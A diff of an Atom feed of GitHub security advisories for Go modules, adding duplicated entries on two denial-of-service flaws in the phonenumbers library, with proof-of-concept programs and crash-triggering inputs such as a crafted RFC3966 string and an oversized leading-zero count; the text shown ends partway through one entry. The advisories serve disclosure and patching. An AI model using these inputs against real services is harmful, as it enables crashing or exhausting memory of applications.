@@ -2,7 +2,7 @@
 <feed xmlns="http://www.w3.org/2005/Atom">
     <id>https://azu.github.io/github-advisory-database-rss/go.rss</id>
     <title>Security Advisory for Go modules</title>
-    <updated>2026-12-07T10:42:15.262Z</updated>
+    <updated>2026-12-08T00:08:53.003Z</updated>
     <generator>github-advisory-database-rss</generator>
     <link rel="alternate" href="https://github.com/advisories?query=type%3Areviewed+ecosystem%3Ago"/>
     <subtitle>Security Advisory for Go modules on GitHub</subtitle>
@@ -11,6 +11,987 @@
     <category term="HIGH"/>
     <category term="MODERATE"/>
     <category term="LOW"/>
+    <entry>
+        <title type="html"><![CDATA[[github.com/nyaruka/phonenumbers/v2] phonenumbers: Unbounded allocation in Format()/IsValidNumber() via untrusted PhoneNumber.NumberOfLeadingZeros]]></title>
+        <id>https://github.com/advisories/GHSA-4h7c-rcfg-mqmw</id>
+        <link href="https://github.com/advisories/GHSA-4h7c-rcfg-mqmw"/>
+        <updated>2026-12-07T22:57:54.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p><code>GetNationalSignificantNumber()</code> allocates a byte slice whose length is taken directly from the <code>number_of_leading_zeros</code> field of the <code>PhoneNumber</code> protobuf message, with no upper bound. This function is called transitively by <code>Format</code>, <code>FormatByPattern</code>, <code>IsValidNumber</code>, <code>GetNumberType</code>, <code>GetRegionCodeForNumber</code>, <code>IsPossibleNumber</code>, <code>GetTimezonesForNumber</code> and others. An application that receives a <code>*phonenumbers.PhoneNumber</code> from an untrusted source (gRPC, protobuf/JSON on a message queue, etc.) and then formats or validates it can be driven to allocate up to ~2 GiB per call from a ~15-byte wire message, causing out-of-memory denial of service.</p>
+<h3 id="details">Details</h3>
+<p><strong>Affected versions:</strong> <code>&lt;= v1.8.0</code> and <code>&gt;= 2.0.0, &lt; 2.0.4</code></p>
+<p>Root cause is in <code>phonenumberutil.go</code> (named <code>phonenumbers.go</code> prior to v1.8.0), function <code>GetNationalSignificantNumber</code>, lines 1494–1506 in v1.8.0:</p>
+<pre><code class="language-go">func GetNationalSignificantNumber(number *PhoneNumber) string {
+    // If leading zero(s) have been set, we prefix this now. Note this
+    // is not a national prefix.
+    nationalNumber := NewBuilder(nil)
+    // Guard GetNumberOfLeadingZeros() &gt; 0 to match upstream and to avoid a
+    // make([]byte, n) panic on a negative count (an invalid but possible input).
+    if number.GetItalianLeadingZero() &amp;&amp; number.GetNumberOfLeadingZeros() &gt; 0 {
+        zeros := make([]byte, number.GetNumberOfLeadingZeros())
+        for i := range zeros {
+            zeros[i] = '0'
+        }
+        nationalNumber.Write(zeros)
+    }
+    ...
+</code></pre>
+<p><code>NumberOfLeadingZeros</code> is the generated accessor for the <code>optional int32 number_of_leading_zeros</code> field of the <code>PhoneNumber</code> proto (<code>phonenumber.pb.go</code>). <code>proto.Unmarshal</code> accepts any 32-bit value for this field. The <code>&gt; 0</code> guard added in v1.8.0 prevents the <code>makeslice: len out of range</code> panic that a negative value used to trigger, but there is still <strong>no upper bound</strong>: any positive value up to <code>0x7fffffff</code> reaches <code>make([]byte, n)</code> directly.</p>
+<p>Data flow for a hostile serialized <code>PhoneNumber</code> with <code>italian_leading_zero=true</code> and <code>number_of_leading_zeros = 200*1024*1024</code>:</p>
+<ol>
+<li><code>proto.Unmarshal</code> decodes the 15-byte wire message into a <code>*phonenumbers.PhoneNumber</code> with the attacker's field values intact.</li>
+<li>Application calls <code>phonenumbers.Format(received, phonenumbers.E164)</code> (or <code>IsValidNumber</code>, <code>GetNumberType</code>, …).</li>
+<li><code>Format</code> → <code>GetNationalSignificantNumber(received)</code>.</li>
+<li><code>received.GetItalianLeadingZero()</code> is <code>true</code> and <code>received.GetNumberOfLeadingZeros()</code> is <code>209715200</code>, which passes the <code>&gt; 0</code> check.</li>
+<li><code>make([]byte, 209715200)</code> allocates 200 MiB, which is then written into the <code>Builder</code> and returned as a string — total allocation across the call exceeds 2 GiB when the several intermediate copies inside <code>Format</code> are included. With <code>number_of_leading_zeros = 0x7fffffff</code> the initial <code>make</code> alone is ~2 GiB.</li>
+</ol>
+<p>The library's own <code>Parse()</code> cannot produce such a value — it derives <code>NumberOfLeadingZeros</code> from the count of literal <code>'0'</code> characters in an input capped at <code>MAX_INPUT_STRING_LENGTH</code> (250) — so this is only reachable when the <code>*PhoneNumber</code> struct itself crosses a trust boundary. None of the transitive callers of <code>GetNationalSignificantNumber</code> clamp the field before use. A reasonable fix is to also cap the value at <code>MAX_LENGTH_FOR_NSN</code> (17) in the same guard.</p>
+<h3 id="poc">PoC</h3>
+<pre><code>go mod init poc
+go get github.com/nyaruka/phonenumbers@v1.8.0
+go get google.golang.org/protobuf/proto
+go run .
+</code></pre>
+<pre><code class="language-go">package main
+
+import (
+        "fmt"
+        "runtime"
+
+        "github.com/nyaruka/phonenumbers"
+        "google.golang.org/protobuf/proto"
+)
+
+func main() {
+        // --- Case A: negative leading zeros (guarded since v1.8.0) ---
+        neg := int32(-1)
+        negNum := &amp;phonenumbers.PhoneNumber{
+                CountryCode:          proto.Int32(1),
+                NationalNumber:       proto.Uint64(6502530000),
+                ItalianLeadingZero:   proto.Bool(true),
+                NumberOfLeadingZeros: &amp;neg,
+        }
+        func() {
+                defer func() {
+                        if r := recover(); r != nil {
+                                fmt.Printf("[CASE A neg] PANIC in Format(): %v\n", r)
+                        }
+                }()
+                out := phonenumbers.Format(negNum, phonenumbers.E164)
+                fmt.Printf("[CASE A neg] no panic; Format()=%q (guard added in v1.8.0)\n", out)
+        }()
+
+        // --- Case B: huge positive leading zeros -&gt; multi-GiB allocation ---
+        // Use 200 MiB so the PoC does not OOM the host; an attacker would send
+        // 0x7fffffff (~2 GiB) and/or many concurrent requests.
+        big := int32(200 * 1024 * 1024)
+        hostile := &amp;phonenumbers.PhoneNumber{
+                CountryCode:          proto.Int32(1),
+                NationalNumber:       proto.Uint64(6502530000),
+                ItalianLeadingZero:   proto.Bool(true),
+                NumberOfLeadingZeros: &amp;big,
+        }
+
+        // Round-trip through the wire format to prove this is reachable from an
+        // untrusted serialized PhoneNumber (e.g. gRPC / message queue).
+        wire, err := proto.Marshal(hostile)
+        if err != nil {
+                panic(err)
+        }
+        fmt.Printf("[CASE B] hostile wire proto is %d bytes\n", len(wire))
+        received := &amp;phonenumbers.PhoneNumber{}
+        if err := proto.Unmarshal(wire, received); err != nil {
+                panic(err)
+        }
+
+        var before, after runtime.MemStats
+        runtime.GC()
+        runtime.ReadMemStats(&amp;before)
+
+        out := phonenumbers.Format(received, phonenumbers.E164)
+
+        runtime.ReadMemStats(&amp;after)
+        fmt.Printf("[CASE B] Format() returned string of len=%d (%.1f MiB)\n",
+                len(out), float64(len(out))/(1024*1024))
+        fmt.Printf("[CASE B] TotalAlloc delta across one Format() call: %.1f MiB\n",
+                float64(after.TotalAlloc-before.TotalAlloc)/(1024*1024))
+        fmt.Println("  -&gt; attacker-controlled int32 drives allocation; max ~2 GiB per call")
+}
+</code></pre>
+<p>Expected output:</p>
+<pre><code>[CASE A neg] no panic; Format()="+16502530000" (guard added in v1.8.0)
+[CASE B] hostile wire proto is 15 bytes
+[CASE B] Format() returned string of len=209715212 (200.0 MiB)
+[CASE B] TotalAlloc delta across one Format() call: 2200.1 MiB
+  -&gt; attacker-controlled int32 drives allocation; max ~2 GiB per call
+</code></pre>
+<h3 id="impact">Impact</h3>
+<p>Applications that accept a serialized <code>phonenumbers.PhoneNumber</code> (protobuf wire, protojson, or an equivalent struct populated from untrusted JSON) and then call any of <code>Format</code>, <code>FormatByPattern</code>, <code>FormatNationalNumberWithCarrierCode</code>, <code>IsValidNumber</code>, <code>IsValidNumberForRegion</code>, <code>GetNumberType</code>, <code>GetRegionCodeForNumber</code>, <code>IsPossibleNumber</code>, <code>GetLengthOfGeographicalAreaCode</code>, <code>GetTimezonesForNumber</code>, or the short-number APIs are affected. A remote, unauthenticated attacker who can supply such a message can force ~2 GiB of allocation per call from a ~15-byte payload; a small burst of concurrent requests exhausts memory and terminates the process (OOM). Applications that only ever obtain <code>*PhoneNumber</code> values via <code>phonenumbers.Parse()</code> on a raw string are <strong>not</strong> affected. In versions <code>&lt;= v1.7.1</code> a negative <code>number_of_leading_zeros</code> additionally caused an immediate <code>makeslice: len out of range</code> panic; the <code>&gt; 0</code> guard in v1.8.0 removed that panic but left the allocation unbounded.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-4h7c-rcfg-mqmw">https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-4h7c-rcfg-mqmw</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-81492">https://nvd.nist.gov/vuln/detail/CVE-2026-81492</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/pull/269">https://github.com/nyaruka/phonenumbers/pull/269</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c">https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/commit/f8908146a0f52100a499a3e940a6243a1d5b1a6a">https://github.com/nyaruka/phonenumbers/commit/f8908146a0f52100a499a3e940a6243a1d5b1a6a</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1">https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4">https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4</a></li>
+<li><a href="https://github.com/advisories/GHSA-4h7c-rcfg-mqmw">https://github.com/advisories/GHSA-4h7c-rcfg-mqmw</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-4h7c-rcfg-mqmw</uri>
+        </author>
+        <category label="severity" term="MODERATE"/>
+        <published>2026-12-07T22:57:50.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[github.com/nyaruka/phonenumbers] phonenumbers: Unbounded allocation in Format()/IsValidNumber() via untrusted PhoneNumber.NumberOfLeadingZeros]]></title>
+        <id>https://github.com/advisories/GHSA-4h7c-rcfg-mqmw</id>
+        <link href="https://github.com/advisories/GHSA-4h7c-rcfg-mqmw"/>
+        <updated>2026-12-07T22:57:54.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p><code>GetNationalSignificantNumber()</code> allocates a byte slice whose length is taken directly from the <code>number_of_leading_zeros</code> field of the <code>PhoneNumber</code> protobuf message, with no upper bound. This function is called transitively by <code>Format</code>, <code>FormatByPattern</code>, <code>IsValidNumber</code>, <code>GetNumberType</code>, <code>GetRegionCodeForNumber</code>, <code>IsPossibleNumber</code>, <code>GetTimezonesForNumber</code> and others. An application that receives a <code>*phonenumbers.PhoneNumber</code> from an untrusted source (gRPC, protobuf/JSON on a message queue, etc.) and then formats or validates it can be driven to allocate up to ~2 GiB per call from a ~15-byte wire message, causing out-of-memory denial of service.</p>
+<h3 id="details">Details</h3>
+<p><strong>Affected versions:</strong> <code>&lt;= v1.8.0</code> and <code>&gt;= 2.0.0, &lt; 2.0.4</code></p>
+<p>Root cause is in <code>phonenumberutil.go</code> (named <code>phonenumbers.go</code> prior to v1.8.0), function <code>GetNationalSignificantNumber</code>, lines 1494–1506 in v1.8.0:</p>
+<pre><code class="language-go">func GetNationalSignificantNumber(number *PhoneNumber) string {
+    // If leading zero(s) have been set, we prefix this now. Note this
+    // is not a national prefix.
+    nationalNumber := NewBuilder(nil)
+    // Guard GetNumberOfLeadingZeros() &gt; 0 to match upstream and to avoid a
+    // make([]byte, n) panic on a negative count (an invalid but possible input).
+    if number.GetItalianLeadingZero() &amp;&amp; number.GetNumberOfLeadingZeros() &gt; 0 {
+        zeros := make([]byte, number.GetNumberOfLeadingZeros())
+        for i := range zeros {
+            zeros[i] = '0'
+        }
+        nationalNumber.Write(zeros)
+    }
+    ...
+</code></pre>
+<p><code>NumberOfLeadingZeros</code> is the generated accessor for the <code>optional int32 number_of_leading_zeros</code> field of the <code>PhoneNumber</code> proto (<code>phonenumber.pb.go</code>). <code>proto.Unmarshal</code> accepts any 32-bit value for this field. The <code>&gt; 0</code> guard added in v1.8.0 prevents the <code>makeslice: len out of range</code> panic that a negative value used to trigger, but there is still <strong>no upper bound</strong>: any positive value up to <code>0x7fffffff</code> reaches <code>make([]byte, n)</code> directly.</p>
+<p>Data flow for a hostile serialized <code>PhoneNumber</code> with <code>italian_leading_zero=true</code> and <code>number_of_leading_zeros = 200*1024*1024</code>:</p>
+<ol>
+<li><code>proto.Unmarshal</code> decodes the 15-byte wire message into a <code>*phonenumbers.PhoneNumber</code> with the attacker's field values intact.</li>
+<li>Application calls <code>phonenumbers.Format(received, phonenumbers.E164)</code> (or <code>IsValidNumber</code>, <code>GetNumberType</code>, …).</li>
+<li><code>Format</code> → <code>GetNationalSignificantNumber(received)</code>.</li>
+<li><code>received.GetItalianLeadingZero()</code> is <code>true</code> and <code>received.GetNumberOfLeadingZeros()</code> is <code>209715200</code>, which passes the <code>&gt; 0</code> check.</li>
+<li><code>make([]byte, 209715200)</code> allocates 200 MiB, which is then written into the <code>Builder</code> and returned as a string — total allocation across the call exceeds 2 GiB when the several intermediate copies inside <code>Format</code> are included. With <code>number_of_leading_zeros = 0x7fffffff</code> the initial <code>make</code> alone is ~2 GiB.</li>
+</ol>
+<p>The library's own <code>Parse()</code> cannot produce such a value — it derives <code>NumberOfLeadingZeros</code> from the count of literal <code>'0'</code> characters in an input capped at <code>MAX_INPUT_STRING_LENGTH</code> (250) — so this is only reachable when the <code>*PhoneNumber</code> struct itself crosses a trust boundary. None of the transitive callers of <code>GetNationalSignificantNumber</code> clamp the field before use. A reasonable fix is to also cap the value at <code>MAX_LENGTH_FOR_NSN</code> (17) in the same guard.</p>
+<h3 id="poc">PoC</h3>
+<pre><code>go mod init poc
+go get github.com/nyaruka/phonenumbers@v1.8.0
+go get google.golang.org/protobuf/proto
+go run .
+</code></pre>
+<pre><code class="language-go">package main
+
+import (
+        "fmt"
+        "runtime"
+
+        "github.com/nyaruka/phonenumbers"
+        "google.golang.org/protobuf/proto"
+)
+
+func main() {
+        // --- Case A: negative leading zeros (guarded since v1.8.0) ---
+        neg := int32(-1)
+        negNum := &amp;phonenumbers.PhoneNumber{
+                CountryCode:          proto.Int32(1),
+                NationalNumber:       proto.Uint64(6502530000),
+                ItalianLeadingZero:   proto.Bool(true),
+                NumberOfLeadingZeros: &amp;neg,
+        }
+        func() {
+                defer func() {
+                        if r := recover(); r != nil {
+                                fmt.Printf("[CASE A neg] PANIC in Format(): %v\n", r)
+                        }
+                }()
+                out := phonenumbers.Format(negNum, phonenumbers.E164)
+                fmt.Printf("[CASE A neg] no panic; Format()=%q (guard added in v1.8.0)\n", out)
+        }()
+
+        // --- Case B: huge positive leading zeros -&gt; multi-GiB allocation ---
+        // Use 200 MiB so the PoC does not OOM the host; an attacker would send
+        // 0x7fffffff (~2 GiB) and/or many concurrent requests.
+        big := int32(200 * 1024 * 1024)
+        hostile := &amp;phonenumbers.PhoneNumber{
+                CountryCode:          proto.Int32(1),
+                NationalNumber:       proto.Uint64(6502530000),
+                ItalianLeadingZero:   proto.Bool(true),
+                NumberOfLeadingZeros: &amp;big,
+        }
+
+        // Round-trip through the wire format to prove this is reachable from an
+        // untrusted serialized PhoneNumber (e.g. gRPC / message queue).
+        wire, err := proto.Marshal(hostile)
+        if err != nil {
+                panic(err)
+        }
+        fmt.Printf("[CASE B] hostile wire proto is %d bytes\n", len(wire))
+        received := &amp;phonenumbers.PhoneNumber{}
+        if err := proto.Unmarshal(wire, received); err != nil {
+                panic(err)
+        }
+
+        var before, after runtime.MemStats
+        runtime.GC()
+        runtime.ReadMemStats(&amp;before)
+
+        out := phonenumbers.Format(received, phonenumbers.E164)
+
+        runtime.ReadMemStats(&amp;after)
+        fmt.Printf("[CASE B] Format() returned string of len=%d (%.1f MiB)\n",
+                len(out), float64(len(out))/(1024*1024))
+        fmt.Printf("[CASE B] TotalAlloc delta across one Format() call: %.1f MiB\n",
+                float64(after.TotalAlloc-before.TotalAlloc)/(1024*1024))
+        fmt.Println("  -&gt; attacker-controlled int32 drives allocation; max ~2 GiB per call")
+}
+</code></pre>
+<p>Expected output:</p>
+<pre><code>[CASE A neg] no panic; Format()="+16502530000" (guard added in v1.8.0)
+[CASE B] hostile wire proto is 15 bytes
+[CASE B] Format() returned string of len=209715212 (200.0 MiB)
+[CASE B] TotalAlloc delta across one Format() call: 2200.1 MiB
+  -&gt; attacker-controlled int32 drives allocation; max ~2 GiB per call
+</code></pre>
+<h3 id="impact">Impact</h3>
+<p>Applications that accept a serialized <code>phonenumbers.PhoneNumber</code> (protobuf wire, protojson, or an equivalent struct populated from untrusted JSON) and then call any of <code>Format</code>, <code>FormatByPattern</code>, <code>FormatNationalNumberWithCarrierCode</code>, <code>IsValidNumber</code>, <code>IsValidNumberForRegion</code>, <code>GetNumberType</code>, <code>GetRegionCodeForNumber</code>, <code>IsPossibleNumber</code>, <code>GetLengthOfGeographicalAreaCode</code>, <code>GetTimezonesForNumber</code>, or the short-number APIs are affected. A remote, unauthenticated attacker who can supply such a message can force ~2 GiB of allocation per call from a ~15-byte payload; a small burst of concurrent requests exhausts memory and terminates the process (OOM). Applications that only ever obtain <code>*PhoneNumber</code> values via <code>phonenumbers.Parse()</code> on a raw string are <strong>not</strong> affected. In versions <code>&lt;= v1.7.1</code> a negative <code>number_of_leading_zeros</code> additionally caused an immediate <code>makeslice: len out of range</code> panic; the <code>&gt; 0</code> guard in v1.8.0 removed that panic but left the allocation unbounded.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-4h7c-rcfg-mqmw">https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-4h7c-rcfg-mqmw</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-81492">https://nvd.nist.gov/vuln/detail/CVE-2026-81492</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/pull/269">https://github.com/nyaruka/phonenumbers/pull/269</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c">https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/commit/f8908146a0f52100a499a3e940a6243a1d5b1a6a">https://github.com/nyaruka/phonenumbers/commit/f8908146a0f52100a499a3e940a6243a1d5b1a6a</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1">https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4">https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4</a></li>
+<li><a href="https://github.com/advisories/GHSA-4h7c-rcfg-mqmw">https://github.com/advisories/GHSA-4h7c-rcfg-mqmw</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-4h7c-rcfg-mqmw</uri>
+        </author>
+        <category label="severity" term="MODERATE"/>
+        <published>2026-12-07T22:57:50.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[github.com/nyaruka/phonenumbers/v2] phonenumbers: Remote panic in Parse() via crafted RFC3966 input with `tel:` after `;phone-context=`]]></title>
+        <id>https://github.com/advisories/GHSA-374v-j3m9-frpm</id>
+        <link href="https://github.com/advisories/GHSA-374v-j3m9-frpm"/>
+        <updated>2026-12-07T22:56:49.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p><code>phonenumbers.Parse()</code> panics with <code>slice bounds out of range</code> when given an RFC3966-style string in which the literal <code>tel:</code> appears <em>after</em> the <code>;phone-context=</code> parameter. <code>buildNationalNumberForParsing</code> locates the two markers with independent <code>strings.Index</code> calls and then slices <code>input[idx("tel:")+4 : idx(";phone-context=")]</code> without checking their relative order, so a start index greater than the end index crashes the goroutine. Because <code>Parse()</code> is the library's primary entry point for raw user-supplied strings, any handler that calls it on untrusted input without a <code>recover()</code> can be terminated by a single ~25-byte request.</p>
+<h3 id="details">Details</h3>
+<p><strong>Affected versions:</strong> <code>&lt;= v1.8.0</code> and <code>&gt;= 2.0.0, &lt; 2.0.4</code></p>
+<p>Root cause is in <code>phonenumberutil.go</code> (named <code>phonenumbers.go</code> prior to v1.8.0), function <code>buildNationalNumberForParsing</code>, lines 2839–2864 in v1.8.0:</p>
+<pre><code class="language-go">indexOfPhoneContext := strings.Index(numberToParse, RFC3966_PHONE_CONTEXT)
+
+phoneContext := extractPhoneContext(numberToParse, indexOfPhoneContext)
+if indexOfPhoneContext &gt;= 0 &amp;&amp; !isPhoneContextValid(phoneContext) {
+    return ErrNotANumber
+}
+if indexOfPhoneContext &gt; 0 {
+    ...
+    indexOfRfc3966Prefix := strings.Index(numberToParse, RFC3966_PREFIX)  // "tel:"
+    indexOfNationalNumber := 0
+    if indexOfRfc3966Prefix &gt;= 0 {
+        indexOfNationalNumber = indexOfRfc3966Prefix + len(RFC3966_PREFIX)
+    }
+    nationalNumber.WriteString(numberToParse[indexOfNationalNumber:indexOfPhoneContext])
+}
+</code></pre>
+<p>Data flow for the input <code>"5;phone-context=+1;tel:x"</code>:</p>
+<ol>
+<li><code>indexOfPhoneContext = 1</code> (position of <code>;phone-context=</code>).</li>
+<li><code>extractPhoneContext</code> returns <code>"+1"</code> (the substring between <code>=</code> and the next <code>;</code>).</li>
+<li><code>isPhoneContextValid("+1")</code> returns <code>true</code> — <code>"+1"</code> matches <code>RFC3966_GLOBAL_NUMBER_DIGITS_PATTERN</code> — so the guard added for CVE-2025-10954 does <strong>not</strong> reject the input.</li>
+<li><code>indexOfPhoneContext &gt; 0</code> is satisfied by the single leading byte.</li>
+<li><code>strings.Index(numberToParse, "tel:")</code> returns <code>19</code> (the <code>tel:</code> inside the trailing parameter), so <code>indexOfNationalNumber = 23</code>.</li>
+<li>The slice expression evaluates to <code>numberToParse[23:1]</code>, and the Go runtime panics: <code>runtime error: slice bounds out of range [23:1]</code>.</li>
+</ol>
+<p>The <code>isPhoneContextValid</code> check introduced in v1.2.2 (commit <code>0479e35</code>, CVE-2025-10954 / GHSA-fmjh-f678-cv3x) validates only the <em>value</em> of the <code>phone-context</code> parameter; it does not enforce that <code>tel:</code> — if present — precedes <code>;phone-context=</code>. Because trailing RFC3966 parameters after a valid <code>phone-context</code> are simply ignored by the validator, an attacker can smuggle <code>tel:</code> anywhere after the context and reach the unguarded slice.</p>
+<p>The call chain from public API is <code>Parse</code> → <code>ParseToNumber</code> → <code>parseHelper</code> → <code>buildNationalNumberForParsing</code>. The input is well under <code>MAX_INPUT_STRING_LENGTH</code> (250), so the length pre-check in <code>parseHelper</code> does not help.</p>
+<h3 id="poc">PoC</h3>
+<pre><code>go mod init poc
+go get github.com/nyaruka/phonenumbers@v1.8.0
+go run .
+</code></pre>
+<pre><code class="language-go">package main
+
+import (
+        "fmt"
+
+        "github.com/nyaruka/phonenumbers"
+)
+
+func main() {
+        inputs := []string{
+                // "tel:" appears as a trailing parameter after a valid +NN phone-context.
+                "5;phone-context=+1;tel:x",
+                "5;phone-context=+49;foo=tel:",
+        }
+        for _, in := range inputs {
+                func() {
+                        defer func() {
+                                if r := recover(); r != nil {
+                                        fmt.Printf("[INPUT %q] PANIC in Parse(): %v\n", in, r)
+                                }
+                        }()
+                        _, err := phonenumbers.Parse(in, "US")
+                        fmt.Printf("[INPUT %q] no panic; err=%v\n", in, err)
+                }()
+        }
+}
+</code></pre>
+<p>Expected output:</p>
+<pre><code>[INPUT "5;phone-context=+1;tel:x"] PANIC in Parse(): runtime error: slice bounds out of range [23:1]
+[INPUT "5;phone-context=+49;foo=tel:"] PANIC in Parse(): runtime error: slice bounds out of range [28:1]
+</code></pre>
+<h3 id="impact">Impact</h3>
+<p>Any application that calls <code>phonenumbers.Parse()</code> (or <code>ParseAndKeepRawInput</code> / <code>ParseToNumber</code> / <code>IsNumberMatchWithOneRawInput</code>) on attacker-controlled string input is affected. A remote, unauthenticated attacker can send a single short string to crash the handling goroutine; if the call site is not wrapped in a <code>recover()</code> (e.g. a bare goroutine, gRPC handler without recovery interceptor, or CLI), the entire process terminates. This is a denial of service — no confidentiality or integrity impact. This issue is distinct from, and a bypass of, the fix for CVE-2025-10954, which addressed a different slice-bounds panic in the same function but did not add an ordering check between the <code>tel:</code> and <code>;phone-context=</code> markers.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-374v-j3m9-frpm">https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-374v-j3m9-frpm</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-81193">https://nvd.nist.gov/vuln/detail/CVE-2026-81193</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/pull/268">https://github.com/nyaruka/phonenumbers/pull/268</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c">https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/commit/d8822927a23f06bbe0fd2fa786540452a08c2487">https://github.com/nyaruka/phonenumbers/commit/d8822927a23f06bbe0fd2fa786540452a08c2487</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1">https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4">https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4</a></li>
+<li><a href="https://github.com/advisories/GHSA-374v-j3m9-frpm">https://github.com/advisories/GHSA-374v-j3m9-frpm</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-374v-j3m9-frpm</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-07T22:56:46.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[github.com/nyaruka/phonenumbers] phonenumbers: Remote panic in Parse() via crafted RFC3966 input with `tel:` after `;phone-context=`]]></title>
+        <id>https://github.com/advisories/GHSA-374v-j3m9-frpm</id>
+        <link href="https://github.com/advisories/GHSA-374v-j3m9-frpm"/>
+        <updated>2026-12-07T22:56:49.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p><code>phonenumbers.Parse()</code> panics with <code>slice bounds out of range</code> when given an RFC3966-style string in which the literal <code>tel:</code> appears <em>after</em> the <code>;phone-context=</code> parameter. <code>buildNationalNumberForParsing</code> locates the two markers with independent <code>strings.Index</code> calls and then slices <code>input[idx("tel:")+4 : idx(";phone-context=")]</code> without checking their relative order, so a start index greater than the end index crashes the goroutine. Because <code>Parse()</code> is the library's primary entry point for raw user-supplied strings, any handler that calls it on untrusted input without a <code>recover()</code> can be terminated by a single ~25-byte request.</p>
+<h3 id="details">Details</h3>
+<p><strong>Affected versions:</strong> <code>&lt;= v1.8.0</code> and <code>&gt;= 2.0.0, &lt; 2.0.4</code></p>
+<p>Root cause is in <code>phonenumberutil.go</code> (named <code>phonenumbers.go</code> prior to v1.8.0), function <code>buildNationalNumberForParsing</code>, lines 2839–2864 in v1.8.0:</p>
+<pre><code class="language-go">indexOfPhoneContext := strings.Index(numberToParse, RFC3966_PHONE_CONTEXT)
+
+phoneContext := extractPhoneContext(numberToParse, indexOfPhoneContext)
+if indexOfPhoneContext &gt;= 0 &amp;&amp; !isPhoneContextValid(phoneContext) {
+    return ErrNotANumber
+}
+if indexOfPhoneContext &gt; 0 {
+    ...
+    indexOfRfc3966Prefix := strings.Index(numberToParse, RFC3966_PREFIX)  // "tel:"
+    indexOfNationalNumber := 0
+    if indexOfRfc3966Prefix &gt;= 0 {
+        indexOfNationalNumber = indexOfRfc3966Prefix + len(RFC3966_PREFIX)
+    }
+    nationalNumber.WriteString(numberToParse[indexOfNationalNumber:indexOfPhoneContext])
+}
+</code></pre>
+<p>Data flow for the input <code>"5;phone-context=+1;tel:x"</code>:</p>
+<ol>
+<li><code>indexOfPhoneContext = 1</code> (position of <code>;phone-context=</code>).</li>
+<li><code>extractPhoneContext</code> returns <code>"+1"</code> (the substring between <code>=</code> and the next <code>;</code>).</li>
+<li><code>isPhoneContextValid("+1")</code> returns <code>true</code> — <code>"+1"</code> matches <code>RFC3966_GLOBAL_NUMBER_DIGITS_PATTERN</code> — so the guard added for CVE-2025-10954 does <strong>not</strong> reject the input.</li>
+<li><code>indexOfPhoneContext &gt; 0</code> is satisfied by the single leading byte.</li>
+<li><code>strings.Index(numberToParse, "tel:")</code> returns <code>19</code> (the <code>tel:</code> inside the trailing parameter), so <code>indexOfNationalNumber = 23</code>.</li>
+<li>The slice expression evaluates to <code>numberToParse[23:1]</code>, and the Go runtime panics: <code>runtime error: slice bounds out of range [23:1]</code>.</li>
+</ol>
